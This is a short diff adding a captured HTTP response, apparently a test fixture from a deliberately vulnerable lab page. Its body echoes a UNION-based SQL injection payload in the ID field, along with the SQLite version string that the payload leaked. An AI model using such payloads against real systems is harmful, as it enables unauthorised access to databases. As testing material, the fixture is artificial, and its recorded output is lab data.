@@ -1,0 +1,4 @@
+HTTP/1.1 200 OK
+Content-Type: text/html
+
+<pre>ID: 1' UNION SELECT null,sqlite_version()-- <br>First name: <br>Surname: db-version:3.39.2</pre>
